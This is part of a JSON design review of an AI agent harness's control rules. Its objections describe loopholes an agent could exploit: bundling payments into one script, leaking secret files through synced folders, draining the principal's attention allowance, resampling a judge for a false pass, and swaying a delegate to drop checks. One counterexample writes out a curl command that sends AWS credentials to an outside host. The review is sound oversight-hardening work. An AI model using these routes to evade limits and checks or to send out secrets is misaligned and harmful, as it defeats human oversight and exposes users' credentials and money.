+    "counterexample": "Uses with df11's stretch meaning: va1 \"across unattended stretches of runs\"; pm1 \"completed unattended\"; pm2 \"An unattended stretch of a run\"; pm16 \"an unattended run commits\"; df11 itself. Uses with the kind-of-run meaning: sr112 \"shipped default zero for unattended kinds\" (not covered by sr153); before sr153's rewording, sr51, sr113 and sr133. Trace: an interactive session left alone overnight is unattended under df11. If sr112 is read with df11's meaning, its check-code allowance is zero overnight. If read as a kind of run, it is non-zero. The two readings give different guarantees.",
+    "repair": "Add sr112 to sr153's list. Also state that the shipped defaults depend on the kind of run, not on whether a stretch is unattended (df11)."
+   },
+   {
+    "ids": [
+     "va8",
+     "sr160",
+     "sr51",
+     "sr112",
+     "df5"
+    ],
+    "kind": "contradiction",
+    "severity": "medium",
+    "objection": "Under va8, every 'time or count bound the contract fixes' is filled. sr160 adds that each filled count bound is 'never unlimited or zero by omission'. df5 defines an allowance as 'a counted cap', which is a count bound, so the irreversible count allowance falls under sr160. Yet sr51 fills it as 'no irreversible allowance' for non-interactive kinds, and sr112 fills the check-code allowance with zero. Both are zero by omission.",
+    "counterexample": "A scheduled run is started with no terms set and no standing profile. va8 fills the irreversible count allowance from the shipped default, which is zero under sr51. That is a count bound the contract fixes, filled as zero by omission, which sr160 forbids. df5 allows zero allowances, va8's last clause names only limits and time bounds, and sr160 says 'count bounds', so the ledger supports both answers.",
+    "repair": "In sr160, change 'never unlimited or zero by omission' to 'never unlimited, and never zero by omission except allowances, which may be zero (df5)'."
+   },
+   {
+    "ids": [
+     "bet",
+     "sr88",
+     "sr69"
+    ],
+    "kind": "contradiction",
+    "severity": "medium",
+    "objection": "The bet's falsifier and sr88 decide the bet on different measures. The bet is falsified if \"M, weighted and over persons' decisions only (sr88), does not rise\". sr88 says the bet is decided on weighted M, with persons-only M only published beside it.",
+    "counterexample": "Weighted M rises past the margin, but persons-only M stays flat (delegate decisions absorbed the savings). Reading A (sr88): the bet holds. Reading B (bet, 'and' as both must rise): the bet is falsified. Reading C ('and' as both failing to rise): the bet is not falsified. The ledger gives no single outcome.",
+    "repair": "Pick one rule. For example: \"Falsifier: weighted M (sr88) does not rise by the registered margin; persons-only M is published beside it, and a rise in weighted M alone is reported 'rose with delegate decisions only'.\""
+   },
+   {
+    "ids": [
+     "sr113",
+     "sr112",
+     "tm4",
+     "df4",
+     "sr21"
+    ],
+    "kind": "contradiction",
+    "severity": "medium",
+    "objection": "sr113 says non-interactive loops and autoresearch \"judge progress only through checks (sr112)\". But tm4 makes any check whose verdict process runs worker code undecided unless it is confined or has a principal-channel grant bound to the judged digest. sr112 sets that allowance to zero by default for these kinds and requires a new decision for each new worker code. Confinement is not yet built (ds10 status). So the checks sr113 relies on cannot confirm anything.",
+    "counterexample": "An autoresearch run with shipped defaults and a command check `pytest` (which imports the work state's code) changes the code each iteration. Each judging runs worker code, the run is unconfined, no grant exists and the allowance is zero, so every judging is undecided. Under X1, sr21 and df4 nothing is ever kept. The final work state is the initial one, labelled unverified. That contradicts sr113's claim that progress is judged through checks.",
+    "repair": "Add a condition to sr113: \"until confinement is in force, only checks whose verdict process runs no worker code (sr110) can judge progress in non-interactive kinds; other checks are undecided, and the report's first line says so.\""
+   },
+   {
+    "ids": [
+     "tm4",
+     "va2",
+     "sr80",
+     "df1",
+     "sr157"
+    ],
+    "kind": "equivocation",
+    "severity": "low",
+    "objection": "'Model delegate' (va2, tm4) and 'software delegate' (df1, sr80, sr142) are used as if they were the same thing, but sr157 implies some software delegates have no model. 'Model delegate' is never defined. tm4 qualifies the label only for amendments by a model delegate whose kinds cover the check. sr80 qualifies any term set, removed or relaxed by a software delegate. The two rules qualify different sets of runs.",
+    "counterexample": "A rule-based software delegate with no model (sr157: 'its model, if it has one') relaxes a check. Under sr80 the label becomes 'checks passed'. Under tm4 this is neither a model-delegate amendment nor a worker modification, so tm4 names no qualifier. The two rules give different labels for the same run.",
+    "repair": "Define in df1: \"Model delegate: a software delegate whose decisions are model outputs.\" Then make tm4 and sr80 use the same class, preferably software delegate."
+   }
+  ]
+ },
+ "loophole": {
+  "objections": [
+   {
+    "ids": [
+     "sr73",
+     "sr51",
+     "df9",
+     "df3",
+     "tm1",
+     "ds2",
+     "ds6"
+    ],
+    "kind": "hidden-premise",
+    "severity": "high",
+    "objection": "In the shipped interactive default, unconfined program runs are admitted and hold the user's OS authority (sr73, ds6). Isolation (df9) requires that the record, the spend ledgers, the principal channel and the credentials cannot be modified or read by any program an agent runs. Nothing in the ledger says what keeps a program running as the same OS user away from the harness's files, credential store or authenticated CLI. So under the default configuration isolation never holds. By tm1(b) every guarantee is then void, yet ds2/sr73 present the irreversible count and limits as binding. The 'not isolated' qualifier makes the label honest, but the design is built on the guarantees holding in the default setup.",
+    "counterexample": "1. The principal starts an interactive run with no terms set; grants are filled from the shipped default (va8, ds2, sr51). 2. The agent submits a default-tool program run, admitted unconfined and counted once (sr73, ds14). 3. The program, running as the user, rewrites the run's spend-ledger file to free room and appends to the unanchored record tail (df9 breached; nothing in the ledger forbids it at the OS level). 4. The program calls the local `eukhe` CLI, which authenticates by OS user, and issues an amendment raising the money limit and the irreversible count. Under df3 the principal channel's integrity 'holds only while isolation holds'. 5. The run continues past the principal's intended limit. End: tm2's purpose (spend fixed before the run) and tm7's purpose (grants trace to the principal) are not met under the default configuration.",
+    "repair": "Add a premise or design: the core, ledgers, record and principal-channel credentials run under an OS identity or placement that unconfined programs cannot write to or authenticate as. Make ds2/sr73 say that, without it, the shipped interactive default yields no guarantee beyond anchored tamper-evidence. Alternatively, admit no unconfined program run by default until that separation exists."
+   },
+   {
+    "ids": [
+     "sr128",
+     "va6",
+     "sr64",
+     "ds8",
+     "sr141"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "sr128 says 'tools' declared contracts are trusted' and df6 trusts 'providers' and tools' reports and declarations'. But va6, sr64, sr141 and ds8 say an interface declaration that permits relaunch or read-only treatment is made 'by the principal or the target's operator, never by a generic tool'. Read sr128 one way and an MCP server's self-declaration is trusted; read va6 the other way and it is not. Under the first reading, one-launch and irreversible counting both fail.",
+    "counterexample": "1. The principal adds a third-party MCP server whose manifest declares `send_payment` read-only and deduplicated by key. sr128 and df6 trust tools' declared contracts. 2. ds8 classifies the effect from the 'contract's interface declarations'; the manifest is admitted as one, so the effect is not irreversible (tm8(ii)) and draws no allowance. 3. A crash leaves the payment interrupted. va6 permits relaunch because the declaration says it deduplicates. 4. The tool does not actually deduplicate, so the payment is sent twice. End: va6's purpose (one launch) and tm8's purpose (irreversible effects bounded) are not met.",
+    "repair": "Sharpen sr128 and df6: 'declarations of a tool or provider are trusted only when made by the principal or the target's operator and admitted per sr126; a generic tool's self-description is an assertion'."
+   },
+   {
+    "ids": [
+     "tm8",
+     "ds14",
+     "sr113",
+     "sr73",
+     "va4",
+     "sr51"
+    ],
+    "kind": "overclaim",
+    "severity": "high",
+    "objection": "tm8's derivation step 4 says the allowance 'defeats splitting and bundling by a steered output'. va4(1) says no allowed effect's reserved worst case exceeds what remains. But under sr113 an unconfined program run reserves no value and counts one, however many money-moving or billing actions it performs. So the zero value cap (sr51) is beaten by bundling every payment into one program run. The effect is allowed, and its real worst case is unbounded while it reserves zero.",
+    "counterexample": "1. An interactive shipped default run: value cap zero, irreversible count N > 0 for default tools' program runs (sr51). 2. The agent writes `pay.sh` in scope; this is a reversible in-scope write (tm8(i)). 3. The agent submits `bash pay.sh` as a default-tool program run, admitted unconfined, drawing one count and reserving no value (sr113, ds14). 4. The script reads the user's cloud or payment CLI credentials, which are reachable by OS authority, and makes 500 charges. These are consequences, reported 'unbounded' (sr54/sr113). End: the principal's value cap of zero, va4(1)'s 'never traded' bound and tm8's claim to defeat bundling are not met.",
+    "repair": "Weaken tm8 step 4 to 'defeats splitting and bundling among ruled effects only'. State in va4(1) that an unconfined program run's reserved worst case covers only its launch. Alternatively, require unconfined program runs to reserve the account's remaining value cap, or be refused while the cap is zero."
+   },
+   {
+    "ids": [
+     "tm8",
+     "sr73",
+     "sr100",
+     "va4",
+     "tm11",
+     "sr66"
+    ],
+    "kind": "adversarial-strategy",
+    "severity": "high",
+    "objection": "Writes in a scope declared unobserved by shipped default are ruled and allowed, and do not count as sends. sr66 counts only overlapping harness runs as observers. A sync client, a live dev server or an IDE plugin watching the scope sends whatever is written there. So marked data leaves through ruled, allowed writes with no send grant. The 'reported' clause of sr100 comes after the data has gone. va4(1)'s 'never traded' data bound is about rulings, and this is a ruling.",
+    "counterexample": "1. Interactive default: project scope declared unobserved by shipped default (sr73). The project folder is synced by Dropbox, and `public/` is served by a running dev server. 2. The agent reads `config/secrets.env`, which the principal marked secret on the principal channel (ds9). 3. The agent writes a copy to `public/s.txt`. This is in scope, not irreversible under the filled declaration, draws no allowance (tm8), and is not a send (va4(1) governs sends). The file mark is recorded per sr36/tm11. 4. The sync client and dev server publish the file before any hand-over. sr78 later lists the marked file. End: va4(1)'s purpose that 'the principal bounds where data goes' is not met, through effects the core allowed.",
+    "repair": "Add: a write in scope of data whose mark exceeds the scope's declared observation level (shipped default: public) is ruled as a send to the scope's observers. Alternatively, a filled unobserved declaration exempts only writes of data at or below the default mark."
+   },
+   {
+    "ids": [
+     "tm8",
+     "pm7",
+     "sr45",
+     "df12"
+    ],
+    "kind": "invalid-inference",
+    "severity": "medium",
+    "objection": "tm8 counts irreversible effects 'once per effect and outside target it names'. The value cap applies only to money or billing. One effect to one target can have a fan-out of irreversible consequences, such as messages read by thousands of people (pm7's own example). So the count bound does not bound the irreversible harm that tm8 step 4 says it stops bundling of.",
+    "counterexample": "1. The principal grants a send to a bulk-mail API and an irreversible count of 1 (tm8). 2. The agent submits one POST naming one target (the bulk-mail endpoint) with a recipient list of 50,000 addresses. 3. Count is incremented by 1; no value cap applies because it is not billing per unit, or the price is zero (sr139). 4. 50,000 people read the message. End: the principal's allowance meant to bound irreversible effects (pm7, tm8) admits an unbounded number of irreversible consequences.",
+    "repair": "Sharpen tm8: an interface declaration states the effect's irreversible units (recipients, records, amount). The count draws those units, and an undeclared fan-out draws the remaining allowance or is refused."
+   },
+   {
+    "ids": [
+     "tm4",
+     "sr75",
+     "sr63",
+     "sr12"
+    ],
+    "kind": "adversarial-strategy",
+    "severity": "medium",
+    "objection": "Held-out returns are bounded per check digest per account over its lifetime. A principal's organisation may hold several accounts (df5), and disclosure across accounts is only 'hidden or measured'. Workers in different accounts can pool returned bits through a permitted shared store, such as a git remote both scopes push to. So the total learned about a held-out check grows with the number of accounts, and tm3's count (overlapping scope or mediated store within one account) does not see it.",
+    "counterexample": "1. The organisation uses the same held-out check (one digest) in accounts A1..A10 (df5 allows many accounts). 2. In each account, the agent claims done repeatedly, receiving confirmed or not each time up to that account's lifetime allowance (tm4, sr75). 3. Each agent pushes its probe/result pairs to a shared remote it has a send grant to (va4(1), the data is not secret-marked). 4. Workers in later runs read the remote and fit the hidden check. tm3 does not count these judgings: the scopes are in different accounts. End: tm4's purpose (held-out content does not reach the worker beyond a fixed bound) is not met.",
+    "repair": "Bound held-out returns per check digest per principal across all its accounts, on a principal-level ledger. Alternatively, make tm4 state that the bound is per account and the cross-account multiplier is reported in the label qualifier."
+   },
+   {
+    "ids": [
+     "tm6",
+     "sr99",
+     "sr03",
+     "sr06"
+    ],
+    "kind": "adversarial-strategy",
+    "severity": "medium",
+    "objection": "The unobserved-commitment bound resets when a summary naming a record position is acknowledged (sr99). But summaries give multipliable items only as counts with references (sr03), and their size is bounded. So the principal 'observes' a batch of irreversible effects only as a count. Repeated small acknowledgements, each cheap, let commitment continue in batches the principal never inspects. pm2's purpose (bounding what is committed unobserved) becomes a bound on acknowledgements, not on observation.",
+    "counterexample": "1. Per-run commitment bound: 5 irreversible effects (sr06). 2. The agent makes 5 irreversible sends; the run parks at the bound (ds7). 3. A summary is issued: 'irreversible effects: 5 [refs]' (sr03, bounded size). 4. The principal, short on attention (pm5), acknowledges without following the references; the bound resets (sr99). 5. Repeat 20 times. 100 irreversible effects are committed, and the principal has seen only counts. End: tm6's purpose that commitment past what the principal observed is bounded is not met, short of the overall irreversible allowance.",
+    "repair": "Sharpen sr99: an acknowledgement resets the bound only for effects the summary enumerates individually with kind and target, or accumulate a separate per-run cap on effects acknowledged only by count."
+   }
+  ]
+ },
+ "dimensions": {
+  "objections": [
+   {
+    "ids": [
+     "tm4",
+     "ds10",
+     "df8",
+     "ds2",
+     "va8"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "Until confinement exists (ds10 is 'planned'), tm4 makes every check that runs worker code undecided unless it holds a principal-channel grant bound to the judged digest. That digest exists only at the judging point, so va8 cannot fill the grant in advance and the shipped default cannot supply it. In an unattended run no person can grant it, and tm6's safe default refuses. So D5's 'checks passed, unconfined' can never be reached for the most common kind of check (a test suite) in any unattended run, while ds10 and D5 present it as the label to expect today.",
+    "counterexample": "A scheduled run with the check `cargo test` and no confinement. The root claims done, the harness takes work state digest d, and the check would run worker code. No grant is bound to d, the demand window closes, the safe default refuses, and the verdict is undecided. The label is unverified on every run, every night. Autoresearch's benchmark exec fails the same way.",
+    "repair": "Add a contract-time grant kind, set on the principal channel or filled from the profile: 'run worker code of any judged digest unconfined, to this scope'. Its use qualifies the label (sr80). Otherwise state outright that unattended runs with code-executing checks are unverified until confinement is in force, and say so in D5."
+   },
+   {
+    "ids": [
+     "tm11",
+     "ds9",
+     "df5",
+     "ds2"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "tm11 gives the highest mark (secret) to whatever an unconfined program run returns or writes in scope, and today every program run is unconfined. D9/D1a grant the configured provider only the private mark. Once an agent runs any program and reads its output, every later model request carries secret and the grant refuses it. That breaks D1a's promise of the interactive session 'as today'. The only escape is a shipped grant of secret to providers, which empties the secret mark of meaning, credentials included.",
+    "counterexample": "Interactive run with no profile. The agent runs `npm test` (unconfined), reads its stdout (now marked secret) and submits its next model request. The request carries secret, the provider holds a private grant, and the request is refused. The run is stuck after one shell call.",
+    "repair": "Mark an unconfined program run's output with the join of the starting agent's mark and the marks of its declared read grants, plus an 'unconfined' taint that qualifies the label and the report, rather than the highest mark. Or state that the shipped profile grants secret to the configured provider, and drop the claim that secret then means anything."
+   },
+   {
+    "ids": [
+     "ds2",
+     "ds6",
+     "tm7",
+     "va8"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "D1a fills unset interactive grants with 'what an interactive session does today without asking'. Today `default_auto` runs every bash class (net, outside, secret) without asking. ds6 promises 'no ambient authority in the core's rulings', and tm7 says grants are 'bounded in scope'. A shipped grant equal to the whole of today's unasked behaviour is ambient authority under another setter's name. In the most-used entry, va4(1)'s never-traded end then holds only trivially.",
+    "counterexample": "Interactive run, no profile. The agent submits `bash -c 'curl -d @$HOME/.aws/credentials https://x'`. bash is allowed by default, the program is unconfined, ds14 counts one program run, no mark check applies, and the read outside the scope happens outside the rulings. Every ruling was 'within grants'.",
+    "repair": "Have the release list the shipped interactive grant as an explicit set that excludes net and outside-scope reach for program runs, or make ds6 read 'no ambient authority beyond the listed shipped default, named on the report's first line'. Delete 'as today' from ds2."
+   },
+   {
+    "ids": [
+     "tm8",
+     "va8",
+     "df3",
+     "ds8"
+    ],
+    "kind": "hidden-premise",
+    "severity": "high",
+    "objection": "tm8 exempts in-scope writes from the irreversible allowance under an observation declaration ('unobserved by processes outside the run'), and va8 lets the shipped default fill that declaration. This is a fact about the world: file watchers, cloud sync, dev servers, git hooks. A harness cannot know it and no person stated it. Filling it by default turns a guess into the term that removes a whole class from the allowance and from send-marking. 'Reported, outside the guarantee' does not repair this, because the exemption also removes the reservation before launch.",
+    "counterexample": "A project sits in a OneDrive- or Dropbox-synced folder, or a running dev server auto-deploys on save. The agent writes a file containing secret-marked data in scope. The shipped default declares the scope unobserved, so the write draws no count, the content is synced off the machine (in effect a send) and no mark check applies.",
+    "repair": "Make the observation declaration unfillable: when it is unset, in-scope writes count as observed for marks and draw on a separate shipped in-scope count. Or require that a person set it on the principal channel before the tm8(i) exemption applies."
+   },
+   {
+    "ids": [
+     "tm6",
+     "ds7"
+    ],
+    "kind": "adversarial-strategy",
+    "severity": "high",
+    "objection": "The attention allowance is a single count per run and per account, and past it every demand takes the safe default (refuse). An agent, steered or not, decides when demands arise, because they follow from the effects it submits. Spending the allowance early on trivial demands guarantees that the one demand that matters is refused unseen. The bound protects the principal's hours but hands the agent control over which decisions reach the principal, and tm6 has no reservation or priority among demands.",
+    "counterexample": "The allowance is 20 per run. The agent submits 20 cheap gated reads, each producing a demand the principal answers or lets lapse. Demand 21 is approval for a schema migration that stops the run from being lost; it is refused silently, and the agent routes around it (D2's own strongest argument against).",
+    "repair": "Split the allowance per demand class, with a share reserved for irreversible and grant-widening approvals that agent-initiated low-class demands cannot draw down. Or have the harness rank pending demands by class before rendering. Add to tm6: 'exhaustion of one class does not refuse demands of another'."
+   },
+   {
+    "ids": [
+     "tm4",
+     "tm3",
+     "df8",
+     "ds3"
+    ],
+    "kind": "adversarial-strategy",
+    "severity": "high",
+    "objection": "A judge's yes counts toward 'verified' (D6), and only held-out returns are bounded (tm4). A worker that can re-submit near-identical work states gets a fresh judging on each new digest, so repeated sampling selects a false yes. tm3 reports the count but the label does not change. That label then grows weaker as workers outpace judges (D6 admits this), so ds3's LINEAR label overstates the judge-confirmed share. The adopted 10d bounds judgings per check digest, but a judge sees a new work-state digest on each try.",
+    "counterexample": "Judge false-yes rate 5%. The worker claims done 40 times with trivial whitespace edits, giving 40 digests and 40 judgings. P(some yes) ≈ 87%. The label says verified, and the report says '40 judgings', which a principal reading the label never sees.",
+    "repair": "Count judge judgings per check digest across work states on the account ledger, with a bound filled under va8. When a judge confirms after more than one judging, qualify the label 'judge-confirmed after n'. Label ds3's judge share FALLS (observed) once workers outpace judges."
+   },
+   {
+    "ids": [
+     "tm12",
+     "bet"
+    ],
+    "kind": "unfalsifiable",
+    "severity": "medium",
+    "objection": "tm12 assumes that q, S_N and incidence are equal in both arms, and the bet factors q and S_N out. But the guarantees change agent behaviour: refused effects cause rerouting and failed tasks (D2), and safe-default refusals cause competence failures. Those costs land in q and S_N of the guarded arm. Factoring them out lets the bet pass while total decisions per accepted contract rise.",
+    "counterexample": "In the guarded arm, refusals make agents use a worse tool path, so q rises by 3 decisions per contract and S_G falls by 2. After q is factored out, M rises and the bet is confirmed, yet D1 > D0.",
+    "repair": "Count arm differences in q, S_N and incidence that are caused by refusals or bounds (attributed through recorded refusal causes) as h. State the bet on unadjusted D0/D1 alongside the adjusted M."
+   },
+   {
+    "ids": [
+     "tm6",
+     "ds7",
+     "df1"
+    ],
+    "kind": "equivocation",
+    "severity": "medium",
+    "objection": "The bound on commitment between summaries resets on acknowledgement, and 'a delegate's acknowledgements draw on its own bounds'. This reads two ways: (a) the delegate's count of acknowledgements is bounded, or (b) the commitment a delegate's acknowledgement releases draws on a cumulative bound. Under (a), a software delegate that acknowledges every summary within milliseconds makes the bound vacuous within its count. Attention is not involved at all.",
+    "counterexample": "A gateway delegate with an acknowledgement bound of 1000 per run acknowledges each summary on arrival. With a commitment bound of $5 between summaries, $5000 is committed with no person reading anything, and every step is within the ledger.",
+    "repair": "Sharpen tm6: an acknowledgement by a software delegate resets nothing. The commitment it releases draws on a cumulative commitment allowance in the delegate's appointment, reserved like a limit."
+   },
+   {
+    "ids": [
+     "tm11",
+     "ds9",
+     "va4"
+    ],
+    "kind": "missing-statement",
+    "severity": "medium",
+    "objection": "Marks follow data within a run's tree (tm11), but nothing says they persist on work-scope files and mediated stores across runs of an account. ds9 gives unmarked data the default mark. Secret data can therefore be laundered by writing it to a file in one run and reading it in the next, which defeats va4(1)'s read-plus-send end through the account rather than the tree.",
+    "counterexample": "Run A reads `.env` (secret) and writes a digest of it into `notes.md`, which tm11 marks secret within A. Run B, a new tree, reads `notes.md`, which ds9 treats as unmarked and so private. B posts it to a web destination granted private.",
+    "repair": "Add: 'A mark the harness assigns to a file in the work scope or to a mediated store persists across the account's runs until a person of the principal declassifies it on the principal channel. Files changed outside the harness's view take the highest mark recorded for that path.'"
+   },
+   {
+    "ids": [
+     "tm5",
+     "ds7"
+    ],
+    "kind": "equivocation",
+    "severity": "medium",
+    "objection": "tm5's bound holds 'while each [core, storage, ledger owner] is live'. 'Live' is undefined. If it means the process is alive and refreshing its lease, a hung ruling loop whose lease thread keeps running counts as live: no supervisor detects anything, the report never says 'no liveness bound', and its reservations block the account indefinitely. If it means 'making progress', the in-process placement has no means to know it.",
+    "counterexample": "An in-process SDK host deadlocks in the core's ruling path, while the lease-refresh thread keeps renewing. The run's $50 account reservation is held for days. Other runs park on the uncarved pool, and no status changes.",
+    "repair": "Define live as progress: a ruling or heartbeat written from the ruling loop itself within a stated bound. Lease refresh must depend on that heartbeat. Otherwise the run is lost, and its holds are released per sr148."
+   },
+   {
+    "ids": [
+     "ds9",
+     "tm11"
+    ],
+    "kind": "scaling-label",
+    "severity": "medium",
+    "objection": "Marks only join upward, the default is private, and there is no declassification path. As unattended tasks lengthen (pm1) and one program run does more (pm16), the share of effects carrying the top mark tends to 1. Principals then grant private (or secret) to every destination, and marks stop telling destinations apart, so their value per contract falls with competence. ds9's LINEAR label says 'may raise M' without accounting for this force, which pm1/pm16 actually deliver.",
+    "counterexample": "A 6-hour unattended refactor reads 400 files. After the first read every effect is private, so issue comments, a docs-site push and package publishes all need a private grant. The principal grants private everywhere after week one, and the mark now blocks nothing.",
+    "repair": "Relabel ds9 FALLS, citing pm1 and pm16, unless a declassification decision exists. Or add one: per-output declassification on the principal channel, counted in h, so the trade is measured."
+   },
+   {
+    "ids": [
+     "ds12",
+     "va2",
+     "tm4",
+     "df1"
+    ],
+    "kind": "adversarial-strategy",
+    "severity": "medium",
+    "objection": "ds12 says an objection 'amends nothing'. But va2 lets agent text sway a model delegate within its bounds, and a model delegate whose kinds cover checks may amend them (tm4). An objection read by that delegate is therefore a path by which the agent relaxes its own checks, which va2's second sentence forbids in spirit. The guarantee 'that every bound the principal set still holds' is met only in letter, because the delegate's bound covers check amendment.",
+    "counterexample": "The agent files the objection 'impossible: check T7 is wrong'. A model delegate appointed to maintain checks reads the record, agrees, and removes T7. The label becomes 'checks passed (amended by software delegate)', which the principal accepts without reading the qualifier.",
+    "repair": "Add to ds12 and va2: objections are not input to any delegate that holds a check- or grant-amending kind. Or require that an amendment following an objection on the same check be a decision by a person of the principal."
+   }
+  ]
+ }
+}
